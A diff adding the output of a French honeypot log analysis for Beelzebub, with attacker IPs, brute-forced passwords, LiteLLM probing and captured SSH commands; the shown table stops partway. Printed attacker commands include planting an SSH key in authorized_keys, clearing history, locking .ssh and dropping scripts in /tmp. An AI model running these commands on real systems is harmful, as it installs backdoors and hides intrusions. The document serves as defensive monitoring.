@@ -1,0 +1,653 @@
+SSH: log/beelzebub.json.1.gz
+SSH: log/beelzebub.json.10.gz
+SSH: log/beelzebub.json.11.gz
+SSH: log/beelzebub.json.12.gz
+SSH: log/beelzebub.json.13.gz
+SSH: log/beelzebub.json.14.gz
+SSH: log/beelzebub.json.15.gz
+SSH: log/beelzebub.json.16.gz
+SSH: log/beelzebub.json.17.gz
+SSH: log/beelzebub.json.18.gz
+SSH: log/beelzebub.json.19.gz
+SSH: log/beelzebub.json.2.gz
+SSH: log/beelzebub.json.20.gz
+SSH: log/beelzebub.json.21.gz
+SSH: log/beelzebub.json.22.gz
+SSH: log/beelzebub.json.23.gz
+SSH: log/beelzebub.json.24.gz
+SSH: log/beelzebub.json.25.gz
+SSH: log/beelzebub.json.26.gz
+SSH: log/beelzebub.json.27.gz
+SSH: log/beelzebub.json.28.gz
+SSH: log/beelzebub.json.29.gz
+SSH: log/beelzebub.json.3.gz
+SSH: log/beelzebub.json.30.gz
+SSH: log/beelzebub.json.4.gz
+SSH: log/beelzebub.json.5.gz
+SSH: log/beelzebub.json.6.gz
+SSH: log/beelzebub.json.7.gz
+SSH: log/beelzebub.json.8.gz
+SSH: log/beelzebub.json.9.gz
+SSH: log/beelzebub.json
+HTTP: log/beelzebub.json.1.gz
+HTTP: log/beelzebub.json.10.gz
+HTTP: log/beelzebub.json.11.gz
+HTTP: log/beelzebub.json.12.gz
+HTTP: log/beelzebub.json.13.gz
+HTTP: log/beelzebub.json.14.gz
+HTTP: log/beelzebub.json.15.gz
+HTTP: log/beelzebub.json.16.gz
+HTTP: log/beelzebub.json.17.gz
+HTTP: log/beelzebub.json.18.gz
+HTTP: log/beelzebub.json.19.gz
+HTTP: log/beelzebub.json.2.gz
+HTTP: log/beelzebub.json.20.gz
+HTTP: log/beelzebub.json.21.gz
+HTTP: log/beelzebub.json.22.gz
+HTTP: log/beelzebub.json.23.gz
+HTTP: log/beelzebub.json.24.gz
+HTTP: log/beelzebub.json.25.gz
+HTTP: log/beelzebub.json.26.gz
+HTTP: log/beelzebub.json.27.gz
+HTTP: log/beelzebub.json.28.gz
+HTTP: log/beelzebub.json.29.gz
+HTTP: log/beelzebub.json.3.gz
+HTTP: log/beelzebub.json.30.gz
+HTTP: log/beelzebub.json.4.gz
+HTTP: log/beelzebub.json.5.gz
+HTTP: log/beelzebub.json.6.gz
+HTTP: log/beelzebub.json.7.gz
+HTTP: log/beelzebub.json.8.gz
+HTTP: log/beelzebub.json.9.gz
+HTTP: log/beelzebub.json
+[INFO] Export JSON SOC/SIEM sauvegardé : json/soc_export.json
+[INFO] Export PARQUET attaques par honeypot : json/attacks_by_honeypot.parquet
+
+═══════════════════════════════════════════════
+  ANALYSE CYBER — BEELZEBUB HONEYPOT (ENHANCED)
+═══════════════════════════════════════════════
+
+SSH events: 16320
+HTTP events: 413227
+LiteLLM honeypot 4000: 29 events
+
+TCP events: 5142
+TELNET events: 9
+
+--- 🏷️  STAT PAR TYPE D'HONEYPOT (HTTP ventilé par port) ---
+  21 types
+╭────┬─────────────────────────────────┬────────────┬───────┬────────┬─────────╮
+│  # │            Honeypot             │  Protocol  │ Port  │ Events │ UniqueI │
+│    │                                 │            │       │        │ Ps      │
+├────┼─────────────────────────────────┼────────────┼───────┼────────┼─────────┤
+│  0 │ Apache Maze (directory listing) │ HTTP       │ 8888  │ 410384 │       9 │
+│  1 │ SSH                             │ SSH        │ 22    │  16320 │     107 │
+│  2 │ RDP                             │ RDP        │ 3389  │   1874 │      11 │
+│  3 │ Archive Portal (PHP decoy)      │ HTTP       │ 80    │   1446 │     341 │
+│  4 │ MongoDB                         │ MongoDB    │ 27017 │   1348 │     206 │
+│  5 │ Docker Remote API               │ HTTP       │ 2375  │    755 │      88 │
+│  6 │ WordPress                       │ HTTP       │ 81    │    310 │       3 │
+│  7 │ MSSQL                           │ MSSQL      │ 1433  │    198 │      13 │
+│  8 │ HTTP method example             │ HTTP       │ 8081  │    138 │       3 │
+│  9 │ Redis                           │ Redis      │ 6379  │    105 │       8 │
+│ 10 │ LiteLLM Proxy                   │ HTTP       │ 4000  │    104 │      81 │
+│ 11 │ SMB                             │ SMB        │ 445   │     99 │      14 │
+│ 12 │ PostgreSQL                      │ PostgreSQL │ 5432  │     79 │       5 │
+│ 13 │ Ollama                          │ HTTP       │ 11434 │     65 │      29 │
+│ 14 │ MySQL                           │ MySQL      │ 3306  │     48 │       7 │
+│ 15 │ VNC                             │ VNC        │ 5900  │     33 │       5 │
+│ 16 │ LDAP                            │ LDAP       │ 389   │     26 │       3 │
+│ 17 │ Apache 401                      │ HTTP       │ 8080  │     25 │      11 │
+│ 18 │ Memcached                       │ Memcached  │ 11211 │     12 │       4 │
+│ 19 │ TELNET                          │ TELNET     │ 23    │      9 │       3 │
+│ 20 │ MQTT                            │ MQTT       │ 1883  │      7 │       1 │
+╰────┴─────────────────────────────────┴────────────┴───────┴────────┴─────────╯
+
+--- 🛰️  HONEYNETS TCP : sessions et phases ---
+╭────┬────────────┬───────┬────────┬──────────┬───────────┬────────┬─────╮
+│  # │  Honeypot  │ Port  │ Events │ Sessions │ UniqueIPs │ Phases │ ... │
+├────┼────────────┼───────┼────────┼──────────┼───────────┼────────┼─────┤
+│  0 │ RDP        │ 3389  │   1874 │      941 │        11 │      2 │ ... │
+│  1 │ MongoDB    │ 27017 │   1348 │     1305 │       206 │      3 │ ... │
+│  2 │ MSSQL      │ 1433  │    198 │      121 │        13 │      2 │ ... │
+│  3 │ Redis      │ 6379  │    105 │       54 │         8 │      2 │ ... │
+│  4 │ SMB        │ 445   │     99 │       67 │        14 │      2 │ ... │
+│  5 │ PostgreSQL │ 5432  │     79 │       44 │         5 │      2 │ ... │
+│  6 │ MySQL      │ 3306  │     48 │       48 │         7 │      1 │ ... │
+│  7 │ VNC        │ 5900  │     33 │        9 │         5 │      2 │ ... │
+│  8 │ LDAP       │ 389   │     26 │       12 │         3 │      2 │ ... │
+│  9 │ Memcached  │ 11211 │     12 │        7 │         4 │      2 │ ... │
+│ 10 │ MQTT       │ 1883  │      7 │        4 │         1 │      2 │ ... │
+╰────┴────────────┴───────┴────────┴──────────┴───────────┴────────┴─────╯
+  phases:
+╭───┬─────────────────────────┬───────╮
+│ # │          phase          │ count │
+├───┼─────────────────────────┼───────┤
+│ 0 │ New TCP Session         │  1314 │
+│ 1 │ End TCP Session         │  1313 │
+│ 2 │ New TCP attempt         │  1298 │
+│ 3 │ TCP Session Interaction │  1217 │
+╰───┴─────────────────────────┴───────╯
+
+--- 🧲 Top IP sur honeynets TCP ---
+╭───┬─────────────────┬───────╮
+│ # │    SourceIp     │ count │
+├───┼─────────────────┼───────┤
+│ 0 │ 196.217.240.66  │  1818 │
+│ 1 │ 172.233.120.230 │   429 │
+│ 2 │ 35.240.97.242   │   110 │
+│ 3 │ 137.117.183.113 │    64 │
+│ 4 │ 41.62.19.74     │    58 │
+│ 5 │ 34.140.22.116   │    55 │
+│ 6 │ 35.195.11.198   │    55 │
+│ 7 │ 35.240.22.124   │    55 │
+│ 8 │ 207.175.163.91  │    55 │
+│ 9 │ 34.76.199.251   │    55 │
+╰───┴─────────────────┴───────╯
+
+--- 📦 Payloads TCP les plus fréquents ---
+╭───┬──────────────────────────────────────────────────────────────┬───────╮
+│ # │                           Command                            │ count │
+├───┼──────────────────────────────────────────────────────────────┼───────┤
+│ 0 │ +&àCookie: mstshash=hello                            │   909 │
+│   │                                                      │       │
+│ 1 │ :�admin.$cmdisMaster   │    35 │
+│ 2 │ )9                        │    32 │
+│ 3 │ ),                        │    29 │
+│ 4 │ <�'buildinfo�?$dbadmin │    24 │
+│ 5 │ �(r����|                 │    20 │
+│ 6 │ :�admin.$cmdisMaster   │    20 │
+│ 7 │ GET / HTTP/1.1                                               │    19 │
+│   │ Host: 194.199.227.87:27017                                   │       │
+│   │                                                              │       │
+│   │                                                              │       │
+│ 8 │ JRMIK                                                      │    17 │
+│ 9 │ ;�admin.$cmd����hello�?  │    16 │
+╰───┴──────────────────────────────────────────────────────────────┴───────╯
+
+--- 🍃 MongoDB wire-protocol (décodage CommandRaw) ---
+  809 trames capturées sur le honeypot MongoDB
+  nature réelle du trafic reçu sur 27017:
+╭───┬─────────────────────┬─────╮
+│ # │        kind         │  n  │
+├───┼─────────────────────┼─────┤
+│ 0 │ brut / inconnu      │ 700 │
+│ 1 │ enregistrement TLS  │  70 │
+│ 2 │ trop court          │  36 │
+│ 3 │ wire-protocol Mongo │   3 │
+╰───┴─────────────────────┴─────╯
+  en-têtes Mongo valides: 3 | anomalies de taille annoncée: 678
+╭───┬────────────────────┬────────────┬────────┬───────────┬─────────────────╮
+│ # │        kind        │  claimed   │ actual │ is_attack │    SourceIp     │
+├───┼────────────────────┼────────────┼────────┼───────────┼─────────────────┤
+│ 0 │ enregistrement TLS │   83952406 │ 670.00 │ true      │ 171.105.200.103 │
+│ 1 │ enregistrement TLS │   83952406 │ 662.00 │ true      │ 39.78.253.85    │
+│ 2 │ brut / inconnu     │   16777216 │  27.00 │ true      │ 190.211.112.224 │
+│ 3 │ enregistrement TLS │   83952406 │ 670.00 │ true      │ 121.29.149.167  │
+│ 4 │ brut / inconnu     │          0 │  40.00 │ false     │ 198.235.24.123  │
+│ 5 │ brut / inconnu     │          0 │  39.00 │ false     │ 66.132.172.99   │
+│ 6 │ enregistrement TLS │   83952406 │ 644.00 │ true      │ 66.132.172.99   │
+│ 7 │ brut / inconnu     │ 4261412864 │ 100.00 │ true      │ 66.132.172.99   │
+│ 8 │ brut / inconnu     │ 4278190080 │  35.00 │ true      │ 66.132.172.99   │
+│ 9 │ brut / inconnu     │   33554432 │  40.00 │ true      │ 40.124.180.27   │
+╰───┴────────────────────┴────────────┴────────┴───────────┴─────────────────╯
+
+--- 🕸️  Attaquants multi-protocole (TCP + SSH/HTTP/TELNET) ---
+  262 IP vus sur les honeynets TCP
+╭────┬─────────────────┬────────────┬────────────┬─────────────┬─────────┬─────╮
+│  # │    SourceIp     │ tcp_events │ ssh_events │ http_events │ telnet_ │ ... │
+│    │                 │            │            │             │ events  │     │
+├────┼─────────────────┼────────────┼────────────┼─────────────┼─────────┼─────┤
+│  0 │ 172.233.120.230 │        429 │          0 │         522 │       1 │ ... │
+│  1 │ 90.113.119.212  │         24 │          3 │          94 │       0 │ ... │
+│  2 │ 190.211.112.224 │          2 │         62 │         429 │       0 │ ... │
+│  3 │ 207.175.163.91  │         55 │          0 │           2 │       0 │ ... │
+│  4 │ 172.235.168.35  │         45 │          0 │         317 │       0 │ ... │
+│  5 │ 143.198.238.87  │         25 │          0 │           2 │       0 │ ... │
+│  6 │ 66.132.172.196  │          7 │          0 │           4 │       0 │ ... │
+│  7 │ 194.199.227.87  │          4 │          0 │           4 │       0 │ ... │
+│  8 │ 143.198.225.197 │          3 │          0 │          10 │       0 │ ... │
+│  9 │ 86.54.31.34     │          3 │          0 │           5 │       0 │ ... │
+│ 10 │ 143.110.239.2   │          3 │          0 │           7 │       0 │ ... │
+│ 11 │ 69.5.169.7      │          2 │          0 │           1 │       0 │ ... │
+│ 12 │ 69.5.169.18     │          2 │          0 │           1 │       0 │ ... │
+│ 13 │ 170.64.239.214  │          2 │          0 │           2 │       0 │ ... │
+│ 14 │ 172.22.0.1      │          2 │          0 │          15 │       0 │ ... │
+╰────┴─────────────────┴────────────┴────────────┴─────────────┴─────────┴─────╯
+  honeynets touchés par IP:
+╭────┬─────────────────┬───────────────────╮
+│  # │    SourceIp     │ honeynets_touches │
+├────┼─────────────────┼───────────────────┤
+│  0 │ 172.233.120.230 │                11 │
+│  1 │ 90.113.119.212  │                 4 │
+│  2 │ 170.64.239.214  │                 2 │
+│  3 │ 143.198.238.87  │                 2 │
+│  4 │ 173.255.223.56  │                 1 │
+│  5 │ 20.65.202.51    │                 1 │
+│  6 │ 69.5.169.64     │                 1 │
+│  7 │ 40.124.123.79   │                 1 │
+│  8 │ 165.232.117.234 │                 1 │
+│  9 │ 69.5.169.6      │                 1 │
+│ 10 │ 52.248.43.19    │                 1 │
+│ 11 │ 139.59.59.164   │                 1 │
+│ 12 │ 204.48.30.63    │                 1 │
+│ 13 │ 221.0.9.70      │                 1 │
+│ 14 │ 66.132.186.184  │                 1 │
+│ 15 │ 91.230.168.82   │                 1 │
+│ 16 │ 91.231.89.129   │                 1 │
+│ 17 │ 35.240.22.124   │                 1 │
+│ 18 │ 52.180.139.148  │                 1 │
+│ 19 │ 91.230.168.182  │                 1 │
+╰────┴─────────────────┴───────────────────╯
+--- TOP 10 IPs attaquants (SSH) ---
+╭───┬─────────────────┬───────╮
+│ # │    SourceIp     │ count │
+├───┼─────────────────┼───────┤
+│ 0 │ 51.15.21.86     │  6039 │
+│ 1 │ 163.172.71.202  │  3674 │
+│ 2 │ 89.163.140.136  │  2887 │
+│ 3 │ 62.138.8.174    │   616 │
+│ 4 │ 51.15.21.131    │   431 │
+│ 5 │ 163.172.106.186 │   431 │
+│ 6 │ 163.172.111.70  │   430 │
+│ 7 │ 86.169.76.114   │   160 │
+│ 8 │ 104.105.24.101  │   144 │
+│ 9 │                 │   105 │
+╰───┴─────────────────┴───────╯
+
+--- COMPROMISSION CONFIRMÉE — IPs ayant exécuté des commandes ---
+  229 IPs identifiées
+╭────┬─────────────────┬──────────────╮
+│  # │    SourceIp     │     User     │
+├────┼─────────────────┼──────────────┤
+│  0 │ 51.15.21.131    │ admin        │
+│  1 │ 51.15.21.86     │ admin        │
+│  2 │ 163.172.106.186 │ admin        │
+│  3 │ 163.172.111.70  │ admin        │
+│  4 │ 190.211.112.224 │ root         │
+│  5 │ 146.190.222.214 │ justin       │
+│  6 │ 137.184.107.239 │ william      │
+│  7 │ 24.144.125.147  │ airflow      │
+│  8 │ 146.190.222.214 │ sybase       │
+│  9 │ 137.184.107.239 │ david        │
+│ 10 │ 24.144.125.147  │ amandabackup │
+│ 11 │ 146.190.222.214 │ delta        │
+│ 12 │ 137.184.107.239 │ richard      │
+│ 13 │ 24.144.125.147  │ app          │
+│ 14 │ 146.190.222.214 │ sniping      │
+╰────┴─────────────────┴──────────────╯
+
+--- Score d'intensité par IP (V2 corrigée, top 20) ---
+╭───┬─────────────────┬─────────────┬────────────────────┬─────────────╮
+│ # │    SourceIp     │ total_score │     categories     │ event_count │
+├───┼─────────────────┼─────────────┼────────────────────┼─────────────┤
+│ 0 │ 195.201.234.188 │           5 │ download; priv_esc │           2 │
+╰───┴─────────────────┴─────────────┴────────────────────┴─────────────╯
+
+--- Anomalies DNS (SNI vs Host mismatch) ---
+  0 anomalies
+
+--- Payloads HTTP suspects ---
+  0 payloads
+
+--- Persistence détectée (cron) ---
+  0 events
+
+--- Modifications utilisateurs ---
+  26 events
+
+--- Privilege escalation ---
+  170 events
+
+--- Modifications système (passwd/shadow/sudoers) ---
+  90 events
+
+--- Reconnaissance système ---
+  340 events
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  === NOUVEAUX DÉTECTIONS ENHANCED ===
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+
+--- ⚠️  COMPROMISSIONS CONFIRMÉES (commandes exécutées) ---
+  ( | length) attaquants ayant execute des commandes
+╭───┬─────────────────┬─────────╮
+│ # │    SourceIp     │  User   │
+├───┼─────────────────┼─────────┤
+│ 0 │ 51.15.21.131    │ admin   │
+│ 1 │ 51.15.21.86     │ admin   │
+│ 2 │ 163.172.106.186 │ admin   │
+│ 3 │ 163.172.111.70  │ admin   │
+│ 4 │ 190.211.112.224 │ root    │
+│ 5 │ 146.190.222.214 │ justin  │
+│ 6 │ 137.184.107.239 │ william │
+│ 7 │ 24.144.125.147  │ airflow │
+│ 8 │ 146.190.222.214 │ sybase  │
+│ 9 │ 137.184.107.239 │ david   │
+╰───┴─────────────────┴─────────╯
+
+--- 🎯 Attaquants multicanaux (SSH + HTTP) — RISQUE CRITIQUE ---
+  ( | length) IPs identifiees
+╭───┬─────────────────┬────────────┬─────────────┬────────────────────────╮
+│ # │    SourceIp     │ ssh_events │ http_events │       risk_level       │
+├───┼─────────────────┼────────────┼─────────────┼────────────────────────┤
+│ 0 │ 190.211.112.224 │         62 │         429 │ CRITICAL — multi-canal │
+│ 1 │ 90.113.119.212  │          3 │          94 │ CRITICAL — multi-canal │
+│ 2 │ 194.199.227.10  │         17 │           4 │ CRITICAL — multi-canal │
+╰───┴─────────────────┴────────────┴─────────────┴────────────────────────╯
+
+  ⚠️  Ces IPs ont attaqué à la fois SSH et HTTP — profil avancé
+
+--- 🔍 Scanners HTTP-only (pas d'SSH) ---
+  523 IPs
+╭───┬─────────────────┬─────────────┬─────────────────╮
+│ # │    SourceIp     │ http_events │   risk_level    │
+├───┼─────────────────┼─────────────┼─────────────────┤
+│ 0 │ 178.162.168.4   │      400872 │ LOW — HTTP only │
+│ 1 │ 88.223.173.203  │        5985 │ LOW — HTTP only │
+│ 2 │ 154.6.231.145   │        3500 │ LOW — HTTP only │
+│ 3 │ 172.233.120.230 │         522 │ LOW — HTTP only │
+│ 4 │ 172.235.168.35  │         317 │ LOW — HTTP only │
+│ 5 │ 34.38.231.253   │         123 │ LOW — HTTP only │
+│ 6 │ 192.155.80.102  │          78 │ LOW — HTTP only │
+│ 7 │ 103.172.182.27  │          70 │ LOW — HTTP only │
+│ 8 │ 222.221.197.75  │          24 │ LOW — HTTP only │
+│ 9 │ 216.180.246.181 │          18 │ LOW — HTTP only │
+╰───┴─────────────────┴─────────────┴─────────────────╯
+
+--- 🚨 Destruction de preuves détectée ---
+  36 tentatives  |  2 commandes distinctes
+
+  ← Par commande identique (liste des IPs) →
+
+  ▸ COMMANDE: 18 IPs uniques, 35 events
+      cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~
+      IPs: 172.171.233.230, 172.174.17.234, 172.174.5.146, 172.174.72.225, 172.191.178.196, 183.160.248.172, 191.205.58.17, 20.193.141.133, 20.24.137.18, 4.246.204.51, 40.117.97.0, 40.71.90.11, 47.236.164.190, 49.207.243.119, 52.141.2.20, 52.233.193.61, 74.162.106.25, 91.126.95.174
+
+  ▸ COMMANDE: 1 IPs uniques, 1 events
+      history -c
+      IPs: 196.137.90.150
+
+--- ⛏️  Cryptomining détecté ---
+  0 tentatives
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  🤖 HONEYPOT LiteLLM (port 4000)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  Total events: 29
+  Unique IPs: 11
+
+--- Classification par endpoint ---
+╭────┬──────────────────────────────┬───────┬────────────╮
+│  # │          RequestURI          │ count │ unique_ips │
+├────┼──────────────────────────────┼───────┼────────────┤
+│  0 │ /v1/chat/completions         │     6 │          5 │
+│  1 │ /v1/models                   │     6 │          3 │
+│  2 │ /api/v1/check-version        │     3 │          2 │
+│  3 │ /api/v1/cluster/summary      │     2 │          2 │
+│  4 │ /api/v1/version              │     2 │          2 │
+│  5 │ /api/v1/info                 │     2 │          2 │
+│  6 │ /management/v1/cluster/state │     2 │          2 │
+│  7 │ /cslu/v1/core/conf           │     2 │          2 │
+│  8 │ /decisioncenter-api/v1/about │     2 │          2 │
+│  9 │ /api/v1/models               │     1 │          1 │
+│ 10 │ /v1/.env                     │     1 │          1 │
+╰────┴──────────────────────────────┴───────┴────────────╯
+
+--- Top attaquants ---
+╭────┬─────────────────┬───────╮
+│  # │    SourceIp     │ count │
+├────┼─────────────────┼───────┤
+│  0 │ 172.233.120.230 │     8 │
+│  1 │ 172.235.168.35  │     7 │
+│  2 │ 187.15.91.227   │     4 │
+│  3 │ 205.172.161.237 │     2 │
+│  4 │ 95.133.160.99   │     2 │
+│  5 │ 144.24.19.233   │     1 │
+│  6 │ 157.137.189.141 │     1 │
+│  7 │ 90.113.119.212  │     1 │
+│  8 │ 40.233.3.138    │     1 │
+│  9 │ 34.38.231.253   │     1 │
+│ 10 │ 185.65.133.95   │     1 │
+╰────┴─────────────────┴───────╯
+
+--- User-Agents observés ---
+╭───┬──────────────────────────────────────────────────────────────────┬───────╮
+│ # │                            UserAgent                             │ count │
+├───┼──────────────────────────────────────────────────────────────────┼───────┤
+│ 0 │ Mozilla/5.0 (Windows NT 10.0; WOW64; rv:128.1.0) Gecko/20100101  │     8 │
+│   │ Firefox/128.1.0                                                  │       │
+│ 1 │ Mozilla/5.0 (Macintosh; Intel Mac OS X 14_6) AppleWebKit/537.36  │     7 │
+│   │ (KHTML                                                           │       │
+│ 2 │ artex/0.3.16.1                                                   │     4 │
+│ 3 │ scanner-go/1                                                     │     4 │
+│ 4 │ python-requests/2.34.2                                           │     3 │
+│ 5 │ Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36     │     1 │
+│ 6 │ Python-urllib/3.12                                               │     1 │
+│ 7 │ curl/8.18.0                                                      │     1 │
+╰───┴──────────────────────────────────────────────────────────────────┴───────╯
+
+--- Timeline (dernières 20 requêtes) ---
+╭────┬─────────────────┬──────────────────────────────┬────────────┬───────────╮
+│  # │    SourceIp     │          RequestURI          │ HTTPMethod │ DateTime  │
+├────┼─────────────────┼──────────────────────────────┼────────────┼───────────┤
+│  0 │ 172.235.168.35  │ /api/v1/cluster/summary      │ GET        │ 2026-11-1 │
+│    │                 │                              │            │ 3T21:28:5 │
+│    │                 │                              │            │ 6Z        │
+│  1 │ 144.24.19.233   │ /v1/chat/completions         │ POST       │ 2026-11-1 │
+│    │                 │                              │            │ 5T02:40:3 │
+│    │                 │                              │            │ 0Z        │
+│  2 │ 205.172.161.237 │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 0T00:15:4 │
+│    │                 │                              │            │ 4Z        │
+│  3 │ 205.172.161.237 │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 0T00:15:4 │
+│    │                 │                              │            │ 4Z        │
+│  4 │ 157.137.189.141 │ /v1/chat/completions         │ POST       │ 2026-11-2 │
+│    │                 │                              │            │ 1T17:48:1 │
+│    │                 │                              │            │ 4Z        │
+│  5 │ 95.133.160.99   │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 2T04:37:0 │
+│    │                 │                              │            │ 7Z        │
+│  6 │ 95.133.160.99   │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 2T04:37:1 │
+│    │                 │                              │            │ 2Z        │
+│  7 │ 187.15.91.227   │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 2T05:18:3 │
+│    │                 │                              │            │ 8Z        │
+│  8 │ 187.15.91.227   │ /v1/chat/completions         │ POST       │ 2026-11-2 │
+│    │                 │                              │            │ 2T05:18:3 │
+│    │                 │                              │            │ 9Z        │
+│  9 │ 187.15.91.227   │ /v1/models                   │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 2T07:09:2 │
+│    │                 │                              │            │ 7Z        │
+│ 10 │ 187.15.91.227   │ /v1/chat/completions         │ POST       │ 2026-11-2 │
+│    │                 │                              │            │ 2T07:09:2 │
+│    │                 │                              │            │ 8Z        │
+│ 11 │ 40.233.3.138    │ /v1/chat/completions         │ POST       │ 2026-11-2 │
+│    │                 │                              │            │ 5T01:48:0 │
+│    │                 │                              │            │ 3Z        │
+│ 12 │ 172.233.120.230 │ /api/v1/check-version        │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:1 │
+│    │                 │                              │            │ 1Z        │
+│ 13 │ 172.233.120.230 │ /api/v1/check-version        │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:1 │
+│    │                 │                              │            │ 2Z        │
+│ 14 │ 172.233.120.230 │ /cslu/v1/core/conf           │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:1 │
+│    │                 │                              │            │ 6Z        │
+│ 15 │ 172.233.120.230 │ /api/v1/version              │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:1 │
+│    │                 │                              │            │ 8Z        │
+│ 16 │ 172.233.120.230 │ /api/v1/info                 │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:1 │
+│    │                 │                              │            │ 9Z        │
+│ 17 │ 172.233.120.230 │ /decisioncenter-api/v1/about │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:2 │
+│    │                 │                              │            │ 0Z        │
+│ 18 │ 172.233.120.230 │ /management/v1/cluster/state │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:2 │
+│    │                 │                              │            │ 1Z        │
+│ 19 │ 172.233.120.230 │ /api/v1/cluster/summary      │ GET        │ 2026-11-2 │
+│    │                 │                              │            │ 8T04:20:2 │
+│    │                 │                              │            │ 2Z        │
+╰────┴─────────────────┴──────────────────────────────┴────────────┴───────────╯
+
+  ⚠️  SURVEILLEZ: IPs compromises en SSH qui scannent aussi LiteLLM
+╭───┬────────────────┬───────────────────────────────────────────╮
+│ # │    SourceIp    │                   risk                    │
+├───┼────────────────┼───────────────────────────────────────────┤
+│ 0 │ 90.113.119.212 │ CRITICAL — SSH compromised + LiteLLM scan │
+╰───┴────────────────┴───────────────────────────────────────────╯
+
+--- 🔐 Intelligence mots de passe (TOP 10 bruts) ---
+╭───┬────────────────────────────┬───────╮
+│ # │          Password          │ count │
+├───┼────────────────────────────┼───────┤
+│ 0 │ admin123                   │ 13893 │
+│ 1 │                            │  1954 │
+│ 2 │ 123456                     │    38 │
+│ 3 │ rootssssss23424123123      │    30 │
+│ 4 │ fDDbNTNqxAfSyfj            │    30 │
+│ 5 │ root3245gs5662d34111111111 │    30 │
+│ 6 │ gh0st144gate               │    29 │
+│ 7 │ abcd1234                   │    12 │
+│ 8 │ admin                      │     7 │
+│ 9 │ MawaTsu;28                 │     7 │
+╰───┴────────────────────────────┴───────╯
+
+--- 🔐 Passwords (plaintext) ---
+╭───┬────────────────────────────┬───────╮
+│ # │          Password          │ count │
+├───┼────────────────────────────┼───────┤
+│ 0 │ admin123                   │ 13893 │
+│ 1 │                            │  1954 │
+│ 2 │ 123456                     │    38 │
+│ 3 │ rootssssss23424123123      │    30 │
+│ 4 │ fDDbNTNqxAfSyfj            │    30 │
+│ 5 │ root3245gs5662d34111111111 │    30 │
+│ 6 │ gh0st144gate               │    29 │
+│ 7 │ abcd1234                   │    12 │
+│ 8 │ admin                      │     7 │
+│ 9 │ MawaTsu;28                 │     7 │
+╰───┴────────────────────────────┴───────╯
+
+--- 📊 URLs C2 / Downloaders (top 15) ---
+╭───┬─────────────────────────────────────────────────────────────┬───────╮
+│ # │                           Command                           │ count │
+├───┼─────────────────────────────────────────────────────────────┼───────┤
+│ 0 │ https://github.com/PasarGuard/scripts/raw/main/pg-node.sh)" │     1 │
+╰───┴─────────────────────────────────────────────────────────────┴───────╯
+
+--- 🧾 Commandes exécutées (uniques + count, top 20) ---
+  178 commandes uniques
+╭────┬─────────────────────────────────────────────────────────────────┬───────╮
+│  # │                             Command                             │ count │
+├────┼─────────────────────────────────────────────────────────────────┼───────┤
+│  0 │ uname -a                                                        │   121 │
+│  1 │ ps -eo pid,pcpu,comm --sort=-pcpu | head -n 10                  │    95 │
+│  2 │ sh -c 'for d in /dev/shm /tmp /var/run /mnt /root /; do cd "$d" │    94 │
+│    │  2>/dev/null && pwd && break; done'                             │       │
+│  3 │ cat /proc/cpuinfo | grep processor | wc -l                      │    92 │
+│  4 │ cd /dev/shm || cd /tmp || cd /var/run || cd /mnt || cd /root || │    89 │
+│    │  cd / && cat > netai                                            │       │
+│  5 │ echo SSH_TEST_OK                                                │    80 │
+│  6 │ /bin/./uname -s -v -n -r -m                                     │    71 │
+│  7 │ cd "/tmp" && if [ ! -f "w.sh" ]; then cat > "w.sh" && chmod +x  │    59 │
+│    │ w.sh; fi                                                        │       │
+│  8 │ whoami                                                          │    37 │
+│  9 │ pwd                                                             │    36 │
+│ 10 │ cd ~; chattr -ia .ssh; lockr -ia .ssh                           │    35 │
+│ 11 │ cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1y │    35 │
+│    │ c2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73f │       │
+│    │ cBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWO │       │
+│    │ nvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4M │       │
+│    │ jux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13y │       │
+│    │ CGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu │       │
+│    │ 5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw==                   │       │
